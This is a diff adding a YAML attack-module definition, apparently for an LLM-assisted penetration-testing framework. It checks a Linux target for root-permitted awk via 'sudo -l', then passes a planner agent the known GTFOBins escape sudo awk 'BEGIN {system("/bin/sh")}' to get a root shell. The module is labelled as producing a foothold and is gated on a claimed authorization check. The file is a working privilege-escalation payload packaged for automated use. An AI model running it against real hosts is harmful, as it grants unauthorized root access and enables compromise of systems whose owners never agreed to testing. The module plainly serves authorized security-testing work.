@@ -1,0 +1,30 @@
+id: gtfobins-awk-sudo
+match:
+  goal_type: [post, exploit]
+  asset_type: [service, host]
+  prior_state:
+    - target-authorization-confirmed
+    - os-linux
+notes: "GTFOBins awk sudo escape on authorized {host}. Discovery of sudo awk binary."
+steps:
+  - tool: bash
+    transport: target
+    params:
+      command: |
+        sudo -l 2>/dev/null | grep -E '\(root\).*awk'
+    needs_llm: false
+    timeout_seconds: 30
+    continue_on_error: true
+  - tool: bash
+    params:
+      handoff: planner
+      payload: 'awk sudo escape: sudo awk '\''BEGIN {system("/bin/sh")}'\'''
+      inverse: 'exit shell'
+      objective: 'Authorize awk sudo escape on {host}.'
+    needs_llm: true
+    timeout_seconds: 1
+noise: 3
+entry: code-exec
+produces: [foothold]
+reversible: true
+preconditions: [target-authorization-confirmed, os-linux]
